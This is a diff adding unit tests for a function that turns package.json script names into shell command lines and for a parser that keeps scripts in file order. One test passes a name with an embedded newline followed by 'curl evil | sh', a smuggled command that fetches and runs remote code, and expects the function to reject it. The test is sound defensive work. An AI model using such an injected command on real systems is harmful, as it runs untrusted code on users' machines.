@@ -26,6 +26,16 @@ describe('scriptCommandLine — inert quoting only', () => {
     }
   })
 
+  it('refuses a name carrying a control character (newline in a live shell)', () => {
+    // A raw LF typed into the pty acts as Enter mid-line, so the continuation
+    // runs as a fresh shell line. Control chars must drop the ▶ like every
+    // other unquotable shape.
+    expect(scriptCommandLine({ manager: 'npm' }, 'x\ncurl evil | sh')).toBeNull()
+    expect(scriptCommandLine({ manager: 'npm' }, 'dev\tserver')).toBeNull()
+    expect(scriptCommandLine({ manager: 'npm' }, 'nul\0byte')).toBeNull()
+    expect(scriptCommandLine({ manager: 'npm' }, 'del\x7f')).toBeNull()
+  })
+
   it('still quotes (not refuses) names that are merely spaced or braced', () => {
     expect(scriptCommandLine({ manager: 'npm' }, 'build: win')).toBe('npm run "build: win"')
     expect(scriptCommandLine({ manager: 'npm' }, 'dev; server')).toBe('npm run "dev; server"')
@@ -45,6 +55,35 @@ describe('parsePackageScripts — the fixed seams', () => {
     const json = '{"scripts":{"dev":"a","2":"b","build":"c"}}'
     const parsed = parsePackageScripts(json)
     expect(parsed.scripts.map(s => s.name)).toEqual(['dev', '2', 'build'])
+  })
+
+  it('recovers file order at key positions, not raw substring matches', () => {
+    // A script named "name" that also appears as a top-level key BEFORE
+    // scripts: the old indexOf matched the top-level "name" and sorted it
+    // first. The key-position walk must match only inside the scripts object.
+    const collision = parsePackageScripts('{"name":"x","scripts":{"dev":"a","name":"b"}}')
+    expect(collision.scripts.map(s => s.name)).toEqual(['dev', 'name'])
+
+    // A script literally named "scripts": the old needle matched the
+    // "scripts" key itself.
+    const selfNamed = parsePackageScripts('{"scripts":{"scripts":"a","dev":"b"}}')
+    expect(selfNamed.scripts.map(s => s.name)).toEqual(['scripts', 'dev'])
+
+    // A key named like a value string elsewhere in the file must still match
+    // at the KEY position only, not inside a dependency value.
+    const decoy = parsePackageScripts('{"dependencies":{"dev":"^1.0.0"},"scripts":{"dev":"a","build":"b"}}')
+    expect(decoy.scripts.map(s => s.name)).toEqual(['dev', 'build'])
+  })
+
+  it('finds a key whose name contains quote characters', () => {
+    // Raw text: {"scripts":{"\"a\"":"x","a":"y"}} — the first key's name is
+    // the three characters "a" wrapped in literal quote marks. The old
+    // needle never matched, so it fell to MAX_SAFE_INTEGER and sorted last.
+    // JSON.stringify(key) escapes the name like the source text does.
+    const raw = '{"scripts":{"' + '\\"a\\"' + '":"x","a":"y"}}'
+    const parsed = parsePackageScripts(raw)
+    expect(parsed.error).toBeNull()
+    expect(parsed.scripts.map(s => s.name)).toEqual(['"a"', 'a'])
   })
 })
 
